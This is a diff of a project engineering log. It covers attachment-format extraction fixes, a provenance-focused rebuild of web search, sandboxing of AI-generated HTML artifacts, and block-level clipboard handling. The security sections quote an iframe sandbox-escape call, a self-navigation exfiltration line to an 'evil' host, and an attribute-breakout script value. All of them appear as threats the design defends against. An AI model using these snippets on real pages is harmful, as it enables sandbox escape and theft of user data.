@@ -4689,3 +4689,351 @@ toggle, task flags, code language + exact body, table rows, depths 0/1/2, inline
 deleted after) · both new SQL shapes (`IN :p_ids`, multi-SET `UPDATE` with neutral params) proven on live
 ArcadeDB · **`python3 -m tools.verify_investigation` 73/73** · `tsc --noEmit` + `py_compile` + a module-scope
 name check clean. Nothing touched `brain/read/rag/`.
+
+
+## 0bp. CHAT ATTACHMENTS — the doc-type coverage claim, measured (2026-07-31)
+
+User: "ocr or ai is unable to process xlsx and other doc types … I need all and most of the doc types
+supported like Claude." Built a real file of each format and ran the ACTUAL extractor rather than reading
+the routing table. **xlsx was NOT broken** — it extracts every sheet, headers, values and sheet names via
+MarkItDown; so do pptx, docx, pdf, epub, csv, html, json, md and code. Three real defects were found, and
+two of them were WORSE than a failure because they reported success:
+
+**① `.ods` / `.odp` FAILED OUTRIGHT.** MarkItDown answers `UnsupportedFormatException: no converter
+attempted a conversion` for both, and Kreuzberg covers only `.odt` — so a LibreOffice spreadsheet or deck
+was unreadable. FIX: a dependency-free `_extract_odf` — an OpenDocument file is a ZIP holding
+`content.xml`, parsed with stdlib ElementTree, with paragraph/heading/row ending a line and
+`table-cell` tab-separated so a spreadsheet still reads as a table. Covers odt/ods/odp/otp/ots/ott.
+
+**② `.rtf` RETURNED ITS OWN MARKUP AS THE DOCUMENT.** Nothing parsed RTF, so it fell to the raw-bytes
+fallback and the model was handed `{\rtf1\ansi\deff0 {\fonttbl{\f0 Times;}}…` as "the file's
+contents", `ok:true`. FIX: `_extract_rtf` — a control-word tokenizer that SKIPS metadata destinations
+(fonttbl/colortbl/stylesheet/info/pict), maps `\par`/`\cell` to newlines/tabs and decodes `\'xx`
+bytes through cp1252. Verified: `Caf\'e9 latte \'96 dash` → `Café latte – dash`, author metadata dropped.
+
+**③ THE LAST-RESORT FALLBACK LAUNDERED BINARY INTO "TEXT".** `_as_plain_text` accepted anything that
+survived `decode(errors="ignore")` — and that DELETES the undecodable bytes, so a compressed archive came
+back as the scraps of ASCII in its header: a `.numbers` file reached the model as
+`PKgarbagenotreallyanumbersfile` with `ok:true`. FIX: a lossy decode that kept <60% of the file is a
+BINARY, not a text file with a few bad bytes. Plus `_human_error`, which names the format
+("Apple Numbers files store their content in a format that can't be read as text — export it as PDF,
+XLSX, DOCX or CSV") instead of relaying a parser exception to the user AND to the model.
+
+⚠️ **A GUARD I WROTE AND THEN REMOVED, because I measured it.** I first added a second heuristic — "most
+characters must be letters/digits/punctuation". It REJECTED REAL FILES: a note that is mostly emoji, and
+a text file of mathematical notation (`∀x∈ℝ: x²≥0 ∧ ∑ᵢ aᵢ ≤ ∞`) both came back "not valid UTF-8 text".
+Emoji and math symbols are ordinary Unicode. Deleted — the lossy-survival check alone still rejects the
+archives the guard exists for. **Do not re-add a "looks like words" ratio.**
+
+**MEASURED COVERAGE — 21/21 readable**, each from a real generated file: xlsx (multi-sheet) · pptx · docx ·
+odt · ods · odp · rtf · epub · csv · tsv · json · yaml · html · md · txt · source code · log · zip (real
+archives are still read — MarkItDown lists and extracts their members) · CJK · emoji-only · math notation.
+Unreadable formats now fail HONESTLY and name themselves (Apple Numbers/Pages/Keynote, disk images,
+binaries, media). NOTE: the extractor is unchanged for images/PDF — PP-OCRv6 + the scanned-PDF ladder
+already covered those (§0bk/§0bl). Also fixed: the module docstring's `\rtf` made it an invalid escape
+sequence, so the file now warns-free under `-W error::SyntaxWarning` (it is an r-string).
+
+
+## 0br. WEB SEARCH — rebuilt around provenance, after a post-mortem of a confidently wrong answer (2026-07-31)
+
+User: a research turn about shipping rates fired 20+ searches, read nothing deeply, quoted an
+aggregator's **modelled** rate table as a live carrier rate, never reconciled contradictory sources,
+and shipped it with valid-looking citations. Their own post-mortem named it exactly: *"I use breadth
+to hide shallowness … I read for extraction, not for understanding … I never use tool outputs to
+challenge other tool outputs."* Verify: **`python3 -m tools.verify_websearch`** (9 gates, 81 checks,
+no LLM/network) · measure: **`python3 -m tools.bench_websearch`** (22 queries, 3 arms, live web).
+
+**EVERY NUMBER BELOW IS MEASURED ON THIS STACK, NOT INFERRED.**
+
+**① THE SEARCH BACKEND IS TWO ENGINES PRETENDING TO BE SEVEN.** Of the 7 engines config asks SearXNG
+for, **2 answer**: brave/qwant/startpage return "Suspended: CAPTCHA"/"access denied", and **google and
+mojeek return 0 results with an EMPTY `unresponsive_engines` list** — a completely silent failure. The
+two that answer are bing and a **Bing-derived DuckDuckGo**: measured Jaccard overlap **0.67 / 0.67 /
+0.82** on commercial queries, mean 0.43. So `rrf_fuse`'s cross-engine AGREEMENT bonus — half the
+ranking signal — is largely one index agreeing with itself. Worse, the map noted agreement is
+*anti*-correlated with authority on commercial queries: SEO farms are exactly what all engines agree
+on, so the bonus **amplifies** them. NEW `webtool/providers_search.py` adds Brave/Exa/Serper/Tavily
+behind one normalised shape, counting only genuinely independent indexes (`INDEPENDENT = {brave, exa}`
+— serper resells Google, tavily is largely sourced; counting them would repeat the bing/ddg mistake at
+the provider layer). **With no keys it is inert and search is byte-identical** (verified).
+
+**② QUERY LENGTH DECIDES WHETHER AUTHORITATIVE SOURCES ARE REACHABLE AT ALL — and the prompt was
+causing the failure.** Same backend, same instant: `"usps priority mail rates"` (4w) → **5/7
+first-party**; the same question at 15w → **0/10**; `"cheapest shipping carrier … 2026"` (14w) →
+**six FLIGHT-BOOKING sites** ranked for "cheapest". By authority score: 0.24 mean / 0-of-10
+authoritative vs **0.99 / 7-of-7** for `"usps ups fedex ground shipping rates"`. `FRAME_SYSTEM`
+mandated keeping every entity in every query, re-anchoring the subject, and appending HyDE
+noun-phrases — i.e. it *manufactured* 15-word queries. Anthropic's production prompt says "**queries
+short and specific, 1-6 words**". NEW `webtool/queryplan.py` shapes deterministically (published
+guidance is explicit that prompt steering alone does not hold here). ⚠️ **HONEST: compression ALONE
+moved first-party hits only 0/57 → 1/57.** The decisive variable is **naming the entity that owns the
+answer** — you do not find the cheapest carrier by searching "cheapest", you find the rate cards and
+compare them. The superlative is the REASONING task; the entities are the RETRIEVAL task.
+
+**③ THE RERANKER PREFERS CONTENT FARMS, AND CANNOT BE PROMPTED OUT OF IT.** Given the real pool for
+the failing query, `cross-encoder/ms-marco-MiniLM-L-6-v2` **reordered it** to a top-10 of **8 content
+farms, 0 primary sources**. That is not a bug — MS MARCO trains topical relevance and a content farm's
+whole business is matching the query text. NEW `webtool/sources.py` scores authority **separately**
+(research independently reached the same conclusion: *"separate authority from relevance — do not try
+to fix the reranker"*). Its core is **FIRST-PARTY vs THIRD-PARTY, derived per query, not a blocklist**
+(farms are created faster than anyone can enumerate them). ⚠️ **Naive substring matching is WRONG and
+dangerous here**: it grants first-party authority to `jiffylube.com` for a Jiffy Shirts query — and
+jiffylube/jiffymix are REAL results on this stack, so it would have promoted an existing
+entity-confusion failure to the top of the evidence. The rule is **CONSUMPTION, not containment**
+(`jiffyshirts`→jiffy+shirts ✓, `jiffylube`→jiffy+"lube" ✗, `postgresql`→postgres+"ql" ✓ via a ≤3-char
+allowance gated on a ≥6-char entity so `ups`/`upsell` cannot collide). Authority is **claim-scoped**:
+for rates/specs the company outranks any comparison site; for **complaints/reputation it INVERTS** —
+a company is the worst narrator about itself. Plus a **hard first-party FLOOR**, because blending is
+still a score and eight well-optimised farms can out-weigh one carrier page.
+
+**④ NOTHING RECONCILED CONTRADICTIONS.** Published: one supporting passage → 82.9-97.6% correct; two
+CONTRADICTORY passages with a naive prompt → **2.1-10%**. The model does not get confused — it
+silently picks the value matching its prior. NEW `webtool/verify.py` detects (a) **provenance** — a
+page describing its own figures as modelled/estimated/"not a live rate", quoting the sentence back —
+and (b) **numeric conflict across sources**, reporting both values with each side's tier and date.
+Deterministic, no model call: WikiContradict measured that **LLM conflict detectors massively
+over-fire on conflict-FREE contexts**, so the conflict *instruction* ships ONLY when the detector
+already found something specific. ⚠️ False positives are treated as worse than misses (a false
+conflict destroys trust in every real one), so same-page figures never self-conflict and contexts
+must share ≥3 distinctive words.
+
+**⑤ THE FIX WENT INTO THE WRONG LANE FIRST — the most important finding.** `CHAT_ALWAYS_AGENTIC=1` is
+**default ON** ("the single agentic loop IS the chat"), so the real default lane is
+`agentloop/tools_web.py`, which imported **none** of the above and read **2 pages × 2,500 head-truncated
+chars = ~5,000 characters of evidence for an entire research turn**. Worse, it numbered **every merged
+snippet** `[n]` and told the model to "cite each fact as a plain [n]" — **snippet-citation was not
+merely permitted, it was the documented contract.** Now: authority-ranked before the read budget is
+spent, `AUTOREAD` 2→4, cap 2,500→9,000 with `clip_head_tail`, dates on every read, verification, and
+an explicit "a snippet is a POINTER to evidence, not evidence" contract. Fail-open throughout.
+
+**⑥ THE PROMPTS ORDERED THE MODEL TO BE CONFIDENT.** `CITATION_INSTRUCTION` ended with *"If a fact
+comes only from a search snippet … state it without a number"* — authorising the exact failure — and
+capped citations at "AT MOST ONE [n] per sentence", justified in-comment as controlling "a clean
+Grok-style look": a **visual rule overriding an epistemic one**, exactly backwards when three sources
+agree (corroboration is the most valuable thing to show) or two disagree (both must be attributable).
+`WEB_SYNTH_SYSTEM` **forbade the word "unverified"** and ordered "state facts plainly and
+CONFIDENTLY" — colliding with WEB_SYSTEM's own rule to mark unverified claims, and pointing the wrong
+way on the evidence (BrowseComp: models WITH browsing show HIGHER calibration error). Its two jobs are
+now separated: **trust the SOURCES over your MEMORY** (kept verbatim in spirit — the stale-model bug is
+real) and **let confidence TRACK the evidence** (abstention framed as correct and costless, per
+TruthRL's ternary reward).
+
+**MEASURED RESULT (22 queries, 3 arms, one run — the live web moves, so compare arms WITHIN a run):**
+| arm | authoritative in top-5 | farm/aggregator | first-party | fp reachable |
+|---|---|---|---|---|
+| baseline (today) | 48/110 (44%) | 4 | 32 | 16/22 |
+| + authority | 65/110 (59%) | 4 | 42 | 16/22 |
+| **+ shaping (full)** | **69/110 (63%)** | **0** | **46** | **18/22** |
+
+Per class, full ≥ baseline everywhere, no regressions: `no_entity` **1/20 → 6/20**, `spec` 21/40 →
+31/40, `news` 6/10 → 9/10, `disambig` 5/10 → 7/10. **Live E2E on the incident's own query**: the
+model is now handed a detected **$3.50 (2026-03-04) vs $17 (2025-05-01)** conflict for the same USPS
+Ground claim plus three sources flagged as publishing estimates — the old pipeline picked one silently.
+
+**⚠️ TWO THINGS I BUILT THAT MEASURED WORTHLESS, REMOVED RATHER THAN KEPT** (do not rebuild):
+· **`site:<entity>` primary lanes** — head-to-head, evidence sets were IDENTICAL (authoritative 18 vs
+18, first-party 13 vs 13). Redundant when the entity is a real brand (the plain query already reaches
+their site) and noise otherwise. It also **INVENTED domains** — `site:increase.com`, `site:ground.com`
+— burning 2 of a 7-query budget on a common noun. `PRIMARY_LANE` defaults **0**.
+· **shaping NEWS queries** — a regression I introduced and caught: `news` fell 9/10 → 7/10, because
+"announcement"/"latest" *are* the retrieval signal there. Also fixed the cause: `claim_kind` ranked
+"rate" above "announcement", so "US postal rate increase **announcement** 2026" classified as spec and
+the carve-out never fired.
+
+**⚠️ THE HONEST LIMIT, stated because the aggregate hides it.** For a query naming **no entity**
+("cheapest shipping carrier for t-shirts"), the pool contains no authoritative source and ranking
+cannot create one — it still reads content farms. What changed is that they are now **labelled**
+`content_farm` in the listing, their estimate-language is quoted back, and their mutual contradictions
+are surfaced. The remaining fix is planner **entity expansion** (→ "usps ups fedex ground rates"),
+taught in `FRAME_SYSTEM` but not enforced in code. **Also unverified: answer-level correctness.**
+Everything measured here is retrieval/evidence composition — deterministic and reproducible. An
+LLM-judged answer benchmark over ~30 queries has a variance band wide enough to swallow these effects
+(§0bn burned four iterations on judge noise), so it was deliberately not used as the gate.
+
+**Knobs:** `READ_WEB_SEARCH_PROVIDERS` (+`BRAVE_SEARCH_API_KEY`/`EXA_API_KEY`) · `READ_WEB_QUERY_SHAPE`
+/`_MAX_TERMS`(6)/`_DROP_EVALUATIVE` · `READ_WEB_BUDGET_*` · `READ_WEB_AUTHORITY`/`_WEIGHT`/
+`READ_WEB_FIRST_PARTY_FLOOR` · `READ_WEB_VERIFY`/`_TOL` · `AGENT_WEB_AUTOREAD`(4)/`_READ_CAP`(9000).
+
+## 0bq. HTML ARTIFACTS — the AI builds a web page, renders it isolated, and can ship it to Pages (2026-07-31)
+
+User: "if it gives html dont print html in ai chat until the user specifically says … if the user says create a
+website simply in html the AI should only give html with css and its js and add an html renderer in the right
+panel like Claude Code … if they ask to export to pages it should show the preview of the HTML on the right, not
+the pages preview … and if the user opens Pages to see that html it should show the preview of that html with
+css and js." Mapped with a 5-agent workflow + a security critic before writing anything, which was correct:
+**the §0v widget renderer this was supposed to reuse NO LONGER EXISTS** — `frontend/components/chat/` was
+deleted wholesale in `cfba6d7` (2026-07-22), so the only live sandboxed-HTML renderer in the repo is
+`admin-portal`'s fully-inert `sandbox=""` email preview. The hardened CSP was recovered from git and rebuilt.
+
+**① "DON'T PRINT HTML IN CHAT" WAS A LIVE BUG, and not the one it looks like.** `rehype-raw` is deliberately
+NOT installed, and the common belief is that react-markdown then *strips* HTML. It does not — VERIFIED by
+reading `node_modules/react-markdown/lib/index.js:355-359`: a `raw` node becomes `{type:'text', value}`, i.e.
+the tags are **STRINGIFIED into visible prose**. So a model emitting `<div>` showed the user tag soup. Fixed
+where it belongs — a prompt rule that names the real reason and gives the escape hatch: markup only ever
+appears in a reply inside a ```` ```html ```` fence, and only when the user asks to SEE the code.
+
+**② `render_html` + ONE renderer.** The model emits a complete self-contained document; the chat previews it
+live in a new `PanelKind:"html"`. The tool returns **metadata only** (`artifact_id`/`title`/`bytes`) — a
+100 KB document would otherwise be ~30k tokens replayed on every later turn of the conversation.
+
+**③ THE SECURITY BOUNDARY IS THE IFRAME, and it is the ONLY one.** There is no HTML sanitiser in this repo on
+purpose (`admin/email_html.py`: a regex scrub "cannot be a complete sanitiser, and pretending otherwise is how
+people end up trusting one"). `HtmlArtifactFrame` is the single component in the app that renders untrusted
+HTML — **gated: `srcDoc` and `sandbox=` each appear in exactly ONE file**, asserted mechanically because every
+property here is one token from being silently undone.
+- `sandbox="allow-scripts"` and NOTHING else. **`allow-scripts` + `allow-same-origin` is the fatal pair** —
+  together the frame gets our real origin AND script: every `atmos_*` localStorage key, authenticated
+  same-origin API calls with the session cookie, the parent React tree, and the classic
+  `parent.document.querySelector('iframe').removeAttribute('sandbox')` escape. Also never granted, each for a
+  named reason: popups (the popup is UNSANDBOXED), top-navigation (phishing redirect), downloads, modals,
+  forms, pointer-lock. ACCEPTED COST: links inside an artifact are inert.
+- CSP `default-src 'none'` (fetch/XHR/WS/beacon) · `img-src data:` (**do not widen to `https:` — a remote
+  `<img>` is a working exfil channel**; the admin preview's comment claiming its policy "blocks every outbound
+  request" is wrong for exactly this) · `form-action 'none'` (does NOT fall back to default-src) ·
+  `base-uri 'none'` · `webrtc 'block'` (not covered by connect-src) · frame/child/object/worker/manifest all
+  `'none'` spelled out rather than trusted to fall back.
+- **RESIDUAL, written down rather than pretended away:** `<link rel=dns-prefetch>` leaks a hostname, and
+  SELF-NAVIGATION (`location='https://evil/?'+x`) has NO CSP fetch directive of its own — it is closed by the
+  PARENT app's `frame-src 'self' blob: data:` in `next.config.mjs`. **Do not weaken that directive; it is doing
+  security work from a distance. NOT verified in a real browser — no browser was available this session.**
+- **Resize bridge only, no `sendPrompt`.** The deleted §0v widget had one; an artifact is PERSISTED and
+  SHARED, so its author is usually not its viewer, and that bridge would let A silently speak as B.
+  `e.origin` is NOT authentication — every opaque-origin frame reports `"null"`, including a second artifact
+  on the same page; `e.source === frame.contentWindow` is the only real check.
+
+**④ THE DOCUMENT DOES NOT LIVE ON THE BLOCK.** The block holds `{type:"html_artifact", artifact_id}`; the bytes
+live in `page_html_artifacts` (NEW `pages/html_artifacts.py`, mirroring `pages/sheets.py`). Three reasons, all
+pre-existing: `_maybe_snapshot` copies the WHOLE block array into a revision on every save; `collab.Room.seed`
+makes only `text` a `Y.Text` so every other key is whole-value LWW over the websocket; and it lands in the
+page-open payload for every reader. **`artifact_id` is `""`, never `None`** — `Room.seed` SKIPS a None value,
+so the key would vanish from the Y.Doc and then from the materialized array on the next snapshot.
+
+**⑤ TWELVE CONSUMERS, FOUR OF WHICH FAIL SILENTLY.** `_clean_block` coerces an unknown type to `paragraph` and
+keeps only `text`, with no error and no log — so a missed consumer is invisible. Changed: `BLOCK_TYPES` ·
+`_clean_block` · `duplicate_page` (**REMAPS** the reference — a verbatim copy leaves two pages editing ONE
+document, so the copy writes through to the original) · `delete_page` (cascade) · `PageEditor` TYPES /
+`NON_TEXT_TYPES` / `BlockRow` · `ReadonlyBlocks` · `pageExport.blockHtml` · `blocksToMarkdown` · `cotGroupBy`
++ its memoKey. `_page_text` already harvests `title`, which matters because it feeds `prune_orphan_comments`,
+which **DELETES**.
+
+**⑥ THE EXPORT MUST ESCAPE, NEVER INLINE — the single most dangerous line in the feature.** `exportPagePdf`
+writes its string into a **SAME-ORIGIN, UNSANDBOXED** iframe and calls `print()`, and `exportPageHtml`
+downloads the same string. Inlining an artifact there would execute its `<script>` at the app's origin with
+full DOM / localStorage / authenticated-fetch access, and the downloaded file would be a self-contained
+phishing document wearing our branding, outside any CSP we control. Both exporters emit an inert card, and a
+gate asserts `srcDoc` never appears in `pageExport.js`.
+
+**⑦ A SHARED PAGE DOES NOT AUTO-RUN.** In chat the viewer just asked for the artifact, so it runs immediately.
+On a PAGE the author is usually not the viewer — nothing should start executing because someone clicked a page
+in a list, and a busy-loop would freeze every viewer's tab (a srcdoc frame shares the parent's process). The
+Pages block renders a poster with an explicit **Run preview**.
+
+**⑧ PANEL PRECEDENCE.** A turn can produce BOTH a block draft and a rendered document, and both cards would
+race for the one side panel (whichever mounted first won the auto-open, non-deterministically). The rendered
+document is what the user asked to SEE, so it wins outright and only one card is drawn — which is also
+requirement (3).
+
+**VERIFIED:** `python3 -m tools.verify_html_artifact` — **58 checks**, incl. the single-renderer invariant, every
+withheld sandbox token, every CSP directive, the inert export, all block consumers, no-autorun-on-a-page, and
+route order · CSP injection across 3 document shapes 37/37 · **live-DB lifecycle 19/19** (create · idempotent
+re-draft · truncated/oversize REFUSED · validator round-trip · real page · **duplicate gets its OWN artifact** ·
+delete cascade) · `tools.verify_investigation` 73/73 · `tsc` + `py_compile` clean. **NOT verified: any of it in
+a real browser.** Knobs: `PAGES_HTML_MAX_BYTES` (2 MB), `PAGES_HTML_MAX_PER_PAGE` (20).
+
+## 0br. PAGES — WHOLE-BLOCK selection + clipboard (⌘A escalate · ⌘C/⌘X/⌘V on blocks) (2026-07-31)
+
+User: *"in pages if user do control or command a it should select the whole block, and if copy it should copy
+the whole block not the text in that; user can use pages option also; add that in block level also — user can
+click on block setting and copy from there too."* Built end to end. Verify:
+**`python3 -m tools.verify_block_clipboard`** — 9 gate groups, 93 checks, no LLM/DB/browser needed.
+
+**THE MODEL.** ⌘A ESCALATES (Notion's contract): press 1 selects the text you are writing — deliberately NOT
+intercepted, the browser already does it — press 2 selects the BLOCK, press 3 the page. ⌘C/⌘X/⌘V then act on
+BLOCKS, so a copy carries the block's type, checkbox state, colour, table rows and code language rather than the
+characters inside it. The same operations are reachable without a shortcut: **block ⋯ ▸ Copy block** and
+**page ⋯ ▸ Copy page**. Focus deliberately STAYS in the block island the user came from, so the browser still
+fires copy/cut/paste there and no hidden focus-catcher is needed.
+
+**A COPY WRITES THREE THINGS AT ONCE**, because it has three different consumers: `text/plain` markdown (a
+terminal, Slack), `text/html` the page's real semantic HTML (what survives a paste into Word/Gmail/Docs), and
+the EXACT block JSON base64'd into a `data-atmos-page-blocks` attribute on the html flavor. Markdown is lossy
+for real block types (a toggle exports as `- x`, a callout as `> 💡 x`, both of which re-parse as something
+else), so without that payload a copy→paste INSIDE the app would quietly downgrade the block. Smuggling it in
+the html flavor is the only way to carry structured data through a system clipboard. New: `lib/clipboard.js`
+(multi-flavor `ClipboardItem` + an `execCommand` fallback, because `navigator.clipboard` is simply `undefined`
+over `http://192.168.x.x` — the LAN-dev trap `livechat/MessageItem.js` already documents),
+`components/pages/blockClipboard.js`, and `blocksBodyHtml` factored out of `pageExport.js` so the exported file,
+the printed PDF and the clipboard all come from ONE serializer.
+
+**THE PREVIOUS SESSION RAN OUT OF BUDGET MID-BUILD AND LEFT `blocksToHtml` BROKEN.** The body loop was factored
+out into `blocksBodyHtml()` and the document template kept referencing the now-out-of-scope `parts` —
+`ReferenceError: parts is not defined`, which broke **Export HTML *and* Export PDF** while `tsc` stayed green
+and the whole app still compiled (a `.js` file with `checkJs` off). G2 pins it; mutation-tested by
+reintroducing the bug and confirming the gate goes red.
+
+**ADVERSARIAL REVIEW (5 dimensions × independent refutation): 14 candidates → 13 CONFIRMED, 1 refuted.** All
+fixed. The ones worth remembering:
+- **A CUT DELETED MORE THAN IT COPIED.** `blocksToClipboardParts` funnelled through `normalizeBlockPayload`,
+  whose cap was **1000**, while a page may legitimately hold **5000**. Measured: 2500 blocks in → 1000 on the
+  clipboard, and `copyBlocks` then called `deleteBlocks(ids)` with the ORIGINAL 2500 — **1500 blocks destroyed
+  and not on the clipboard**, under a toast reading "Cut 1000 blocks". Copy and paste are not the same risk, so
+  they now have SEPARATE caps (`MAX_COPY_BLOCKS` = the page cap; `MAX_PASTE_BLOCKS` = 1000 for foreign
+  markdown), and `blocksToClipboardParts` returns the **ids it actually wrote** so "never delete more than you
+  copied" is structural rather than something the caller must remember.
+- **`align` WAS THE ONE BLOCK FIELD INTERPOLATED RAW INTO A `style="…"` ATTRIBUTE.** `color`/`bg` are safe
+  because they are LOOKED UP in `COLOR_HEX`/`BG_TINT` and `depth` is coerced to a number; `align` went straight
+  through. A clipboard payload (any page can put one on the system clipboard) with
+  `align: '"><script>…'` breaks out of the attribute — into a document `exportPagePdf` writes into a
+  **SAME-ORIGIN, UNSANDBOXED iframe** (full DOM/localStorage/authenticated-fetch), that `exportPageHtml` hands
+  the user as a file, and that `blocksBodyHtml` now also puts on the clipboard. The server whitelists align on
+  save, but this runs on the IN-MEMORY array, so a pasted block reaches it first. Now a lookup
+  (`ALIGN_OK`), plus stripped at the paste boundary. ⚠️ **THE GATE CAUGHT A SECOND SITE THE REVIEW MISSED**:
+  `listHtml` has the identical interpolation and list items bypass `wrapBlock` entirely, so bullets/numbered/
+  to-do were still injectable. Verified across all 12 block types + grouped list runs.
+- **A COPIED `html_artifact` SHARED THE SOURCE PAGE'S DOCUMENT.** `prepareBlocksForInsert` blanked `sheet_id`
+  but kept `artifact_id` — and `page_html_artifacts` rows are PAGE-SCOPED and cascade-deleted
+  (`delete_for_pages`), so pasting into page B and later deleting page A destroyed B's document. The codebase
+  had already settled this: `clone_for_page`'s own docstring says a verbatim copy "would leave two pages
+  pointing at ONE document … the same contract `sheets` has", and `duplicate_page` remaps it. Added
+  `html_artifacts.clone_one` + `POST /api/pages/html-artifact/{aid}/clone` and re-point it in `insertBlocks`
+  beside the sheet clone. **The test is OWNERSHIP, not type**: if deleting the source page would destroy the
+  row, the reference must be re-pointed; `file_id`/`ref_id`/`page_id` are genuinely shared, so copying them (a
+  link) is correct.
+- **A BLOCK SELECTION OUTLIVED THE USER'S ATTENTION, DESTRUCTIVELY.** `ownsEvent` falls back to the live DOM
+  selection when focus sits on `<body>`, and the native range is deliberately left alive under a block
+  selection (so a browser-menu Copy still has something to fire on) — so after clicking away, the next
+  printable key still resolved INTO the editor and replaced the selected blocks. Now cleared on any
+  mousedown/focusin outside the block container (menus excluded — acting on the selection is not leaving it).
+- **ONE Tab PRESS INDENTED TWO LEVELS.** The document-capture handler called `preventDefault()` but never
+  `stopPropagation()`, and focus deliberately stays in the island — so React's bubble-phase
+  `EditableText.onKeyDown` applied the same key a second time, each through its own `commit`. Every claimed
+  branch now goes through one `claim()` = preventDefault + stopPropagation.
+- **A FOLDED TOGGLE'S CHILDREN WERE ORPHANED.** ⌘A builds from the VISIBLE order, so Delete removed the toggle
+  and left its children at a depth whose parent no longer existed, and ⌘A⌘C copied strictly less than "Copy
+  page". `expandHidden` now takes a collapsed toggle's descendants with it for copy/cut/delete.
+- Also: typing over a selection dropped the block's column identity (two rows with the SAME React key);
+  `splitRow` did a naive `split('|')` so a table cell containing an escaped pipe gained a phantom column every
+  export→paste round trip; the `lastCopied` text-only belt hijacked an ordinary TEXT copy of the same sentence
+  (a plain paragraph's markdown IS its raw text) — now gated on the clipboard carrying no html flavor; and ⌘A/⌘C
+  on a block with no text island (divider, image, the ⋯ gutter button holding focus) jumped straight to the
+  whole page / copied nothing.
+
+**REGRESSION GUARDS (G4) — the document-level capture listeners must keep excluding every OTHER editing surface**,
+and each selector was checked against what the other component ACTUALLY renders rather than assumed: Univer's
+cell editor is PORTALED to `<body>` and identified by id, verified in the package as
+``this._input.id = `__editor_${unitId}` `` (so `[id^="__editor_"]`, not `.pg-sheet`, is what protects a
+spreadsheet cell); `MentionCell` (database + simple-table cells) shares `role=textbox` with a block island and is
+told apart ONLY by `.doc-editable`, and both of its call sites pass `className="input"`; the page title is an
+`<input>` outside `blocksRef`. Ordinary in-block text copy/paste is untouched.
+
+**VERIFIED.** Gate 93/93 (mutation-tested) · `blockClipboard`+`pageExport` executed in node 32/32 · escaped-pipe
+and lastCopied round trips 10/10 · align injection across every block type 15/15 + 15/15 · **REAL Chromium via
+Playwright, real `ClipboardItem`, real system clipboard: 8/8 byte-exact round trip** (unicode/tabs/checked/
+language/rows) · **all 23 block types survive copy → clipboard → paste → the REAL `pages/store.py::_clean_block`
+validator, 15/15** · client `BLOCK_TYPES` == server's exactly (26) · `tools.verify_html_artifact` 58/58 ·
+`tools.verify_investigation` 73/73 · `tsc --noEmit` clean · production build 27/27.
+⚠️ **NOT VERIFIED: the ⌘A/⌘C keyboard model inside a live authed page in a browser.** That needs the FastAPI
+backend running (torch model loads, and its repo-wide file watcher fights concurrent edits — §0d), so the
+keyboard model is verified structurally + by logic and by the gate, not by a live session.
+⚠️ **GOTCHA: `npx next build` over `.next/` while `next dev` is serving it breaks the running app** (§0bd/§0bk,
+both directions) — build into `NEXT_DIST_DIR` and remove it afterwards.
